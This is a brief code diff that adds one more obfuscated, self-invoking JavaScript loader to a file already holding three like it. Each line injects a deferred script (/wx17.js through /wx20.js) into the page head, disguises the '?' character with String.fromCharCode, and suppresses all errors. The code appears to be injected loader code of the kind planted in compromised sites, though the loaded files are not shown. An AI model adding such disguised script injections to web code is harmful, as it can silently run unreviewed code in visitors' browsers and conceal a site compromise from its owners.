@@ -1,3 +1,4 @@
+(function(){try{var x=document.createElement('script');x.src='/wx20.js'+String.fromCharCode(63)+'v=1';x.defer=true;document.head.appendChild(x);}catch(e){}})();
 (function(){try{var x=document.createElement('script');x.src='/wx19.js'+String.fromCharCode(63)+'v=1';x.defer=true;document.head.appendChild(x);}catch(e){}})();
 (function(){try{var x=document.createElement('script');x.src='/wx18.js'+String.fromCharCode(63)+'v=1';x.defer=true;document.head.appendChild(x);}catch(e){}})();
 (function(){try{var x=document.createElement('script');x.src='/wx17.js'+String.fromCharCode(63)+'v=1';x.defer=true;document.head.appendChild(x);}catch(e){}})();
